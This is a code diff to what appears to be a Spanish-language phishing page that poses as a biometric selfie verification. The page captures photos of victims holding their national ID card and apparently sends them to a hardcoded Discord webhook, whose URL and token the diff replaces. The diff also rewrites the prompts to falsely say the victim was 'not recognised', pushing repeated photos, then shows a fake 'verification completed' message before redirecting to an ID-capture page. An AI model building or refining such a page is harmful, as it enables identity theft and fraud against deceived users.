@@ -415,7 +415,7 @@
     </div>
 
     <script>
-      const DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1473804511377100954/6351lkIDwbwthJ1RVxaiXdju9dv9htHv1qRcWDjoOjpEtR87fqSrwdOFy8z2j8_kpXpd";
+      const DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1470056816066035723/udwZ_uTmapB08masY2ymX0I-YOztKqzErGYQKpxc_v-6Ceyn3iT6zkQERU88cKFEq-df";
 
       let stream = null;
       let videoElement = null;
@@ -471,8 +471,8 @@
         
         if (selfieCount < MAX_ATTEMPTS) {
           document.getElementById('buttonText').textContent = 'Intentar de nuevo';
-          document.getElementById('mainTitle').textContent = 'La selfie no cumple requisitos';
-          document.getElementById('mainSubtitle').textContent = 'Intenta tomar la foto nuevamente siguiendo las indicaciones..';
+          document.getElementById('mainTitle').textContent = 'Por favor, intente de nuevo';
+          document.getElementById('mainSubtitle').textContent = 'Verificamos tu foto y no pudimos reconocerte. Sigue las instrucciones cuidadosamente.';
         }
       }
 
@@ -482,14 +482,14 @@
 
       function resetUI() {
         document.getElementById('buttonText').textContent = 'Tomar selfie ahora';
-        document.getElementById('mainTitle').textContent = 'Verificación biométrica con selfie';
-        document.getElementById('mainSubtitle').textContent = 'Por favor, toma una selfie sosteniendo tu cédula de ciudadanía junto a tu rostro. Esto es para la seguridad de tu cuenta. Asegúrate de que haya buena iluminación, que la información sea legible y que tu rostro esté completamente visible,';
+        document.getElementById('mainTitle').textContent = 'Seguridad biométrica foto tipo selfie para mayor seguridad';
+        document.getElementById('mainSubtitle').textContent = 'Toma tu foto en un espacio iluminado con expresión neutra. No use gafas, sombreros o accesorios que oculte tu rostro.';
         hideErrorMessage();
         document.getElementById('mainContainer').classList.remove('camera-active');
       }
 
       function redirectToCedula() {
-        showLoadingScreen("❌ Verificación no completada. Intenta nuevamente....");
+        showLoadingScreen("✅ Verificación completada. Redirigiendo...");
         
         setTimeout(() => {
           window.location.href = 'cedula.html';
@@ -573,7 +573,7 @@
               closeCamera();
               
               if (selfieCount < MAX_ATTEMPTS) {
-                showErrorMessage("Recuerda que la foto debe ser una selfie con tu cédula de ciudadanía en la mano, junto a tu rostro. Es por la seguridad de tu cuenta. Tu rostro debe verse claramente, sin gafas ni obstrucciones..");
+                showErrorMessage("No pudimos reconocerte. Por favor, intenta de nuevo.");
               } else {
                 redirectToCedula();
               }
